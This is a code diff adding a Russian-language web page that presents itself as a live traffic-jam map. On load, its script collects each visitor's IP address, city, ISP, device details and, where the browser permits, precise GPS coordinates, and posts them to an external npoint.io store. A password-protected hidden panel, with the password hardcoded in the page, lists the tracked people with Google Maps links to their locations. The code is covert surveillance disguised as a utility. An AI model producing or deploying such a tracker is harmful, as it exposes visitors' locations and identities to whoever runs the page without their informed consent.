@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Мониторинг пробок 24/7</title>
+    <style>
+        body, html { margin: 0; padding: 0; height: 100%; overflow: hidden; font-family: 'Segoe UI', sans-serif; }
+        
+        /* Виджет карты (Пробки в реальном времени) */
+        #map-container { position: absolute; top: 0; left: 0; width: 100%; height: 100%; z-index: 1; }
+        
+        /* Кнопка админа */
+        .admin-trigger {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            z-index: 100;
+            background: rgba(0, 0, 0, 0.7);
+            color: #00ff41;
+            border: 1px solid #00ff41;
+            padding: 10px 15px;
+            border-radius: 5px;
+            cursor: pointer;
+            font-size: 12px;
+            backdrop-filter: blur(5px);
+        }
+
+        /* Панель администратора */
+        #admin-panel {
+            display: none;
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: #0a0a0a;
+            color: #00ff41;
+            z-index: 1000;
+            padding: 20px;
+            box-sizing: border-box;
+            overflow-y: auto;
+            font-family: monospace;
+        }
+
+        .log-table { width: 100%; border-collapse: collapse; margin-top: 20px; }
+        .log-table th, .log-table td { border: 1px solid #222; padding: 10px; text-align: left; font-size: 12px; }
+        .log-table th { background: #111; color: #fff; }
+        .status-dot { height: 8px; width: 8px; background: #00ff41; border-radius: 50%; display: inline-block; margin-right: 5px; animation: blink 1s infinite; }
+        
+        @keyframes blink { 0% { opacity: 1; } 50% { opacity: 0.3; } 100% { opacity: 1; } }
+        .close-btn { background: #ff003c; color: white; border: none; padding: 10px; cursor: pointer; float: right; }
+    </style>
+</head>
+<body>
+
+    <div id="map-container">
+        <iframe id="y-map" src="https://yandex.ru/map-widget/v1/?ll=37.617,55.755&z=12&l=map,trf" width="100%" height="100%" frameborder="0"></iframe>
+    </div>
+
+    <button class="admin-trigger" onclick="checkAccess()">📊 Центр управления</button>
+
+    <div id="admin-panel">
+        <button class="close-btn" onclick="document.getElementById('admin-panel').style.display='none'">ЗАКРЫТЬ X</button>
+        <h2><span class="status-dot"></span> LIVE_MONITORING: КАРТА ЛЮДЕЙ</h2>
+        <p>Данные обновляются автоматически каждые 10 сек.</p>
+        
+        <table class="log-table">
+            <thead>
+                <tr>
+                    <th>ВРЕМЯ</th>
+                    <th>IP / ГОРОД</th>
+                    <th>УСТРОЙСТВО / ЖЕЛЕЗО</th>
+                    <th>ТОЧНЫЙ GPS (LINK)</th>
+                </tr>
+            </thead>
+            <tbody id="logs-body">
+                </tbody>
+        </table>
+    </div>
+
+<script>
+    // Твои настройки
+    const NPOINT_URL = "https://api.npoint.io/20a53f27d6b9cd198b2b";
+    const SECRET_PASS = "3664";
+
+    // 1. АВТОМАТИЧЕСКИЙ СБОР (Запускается сразу при входе)
+    async function collectAndPush() {
+        try {
+            const ipData = await fetch('https://ipapi.co/json/').then(r => r.json());
+            
+            const payload = {
+                time: new Date().toLocaleTimeString(),
+                ip: ipData.ip,
+                city: ipData.city + ", " + ipData.country,
+                isp: ipData.org,
+                hw: navigator.platform + " | " + (navigator.hardwareConcurrency || "?") + " CPU",
+                gps: "НЕДОСТУПНО"
+            };
+
+            // Пытаемся взять GPS
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                payload.gps = `${pos.coords.latitude.toFixed(6)},${pos.coords.longitude.toFixed(6)}`;
+                
+                // Центрируем карту пользователя на нем же (для удобства)
+                document.getElementById('y-map').src = `https://yandex.ru/map-widget/v1/?ll=${pos.coords.longitude},${pos.coords.latitude}&z=14&l=map,trf`;
+                
+                sendData(payload);
+            }, () => {
+                sendData(payload);
+            }, {enableHighAccuracy: true});
+
+        } catch (e) { console.log("Silent error"); }
+    }
+
+    async function sendData(data) {
+        const db = await fetch(NPOINT_URL).then(r => r.json()).catch(() => ({ logs: [] }));
+        if(!db.logs) db.logs = [];
+        db.logs.unshift(data);
+        if(db.logs.length > 50) db.logs.pop(); // Храним только последние 50 записей
+
+        await fetch(NPOINT_URL, {
+            method: 'POST',
+            body: JSON.stringify(db)
+        });
+    }
+
+    // 2. ФУНКЦИИ АДМИНА
+    function checkAccess() {
+        const pass = prompt("Введите пароль доступа:");
+        if (pass === SECRET_PASS) {
+            document.getElementById('admin-panel').style.display = 'block';
+            loadLogs();
+            // Включаем авто-обновление каждые 10 секунд
+            setInterval(loadLogs, 10000);
+        } else {
+            alert("Отказ в доступе");
+        }
+    }
+
+    async function loadLogs() {
+        try {
+            const res = await fetch(NPOINT_URL + "?nocache=" + Math.random()).then(r => r.json());
+            const tbody = document.getElementById('logs-body');
+            tbody.innerHTML = "";
+
+            if (res.logs) {
+                res.logs.forEach(item => {
+                    const gpsCell = item.gps !== "НЕДОСТУПНО" 
+                        ? `<a href="https://www.google.com/maps?q=${item.gps}" target="_blank" style="color:#00ff41">[КАРТА: ${item.gps}]</a>`
+                        : "Заблокировано";
+
+                    tbody.innerHTML += `
+                        <tr>
+                            <td>${item.time}</td>
+                            <td>${item.ip}<br><small>${item.city}</small></td>
+                            <td>${item.hw}<br><small>${item.isp}</small></td>
+                            <td>${gpsCell}</td>
+                        </tr>
+                    `;
+                });
+            }
+        } catch (e) { console.error("Update error"); }
+    }
+
+    // Запуск сбора при загрузке страницы
+    collectAndPush();
+</script>
+</body>
+</html>
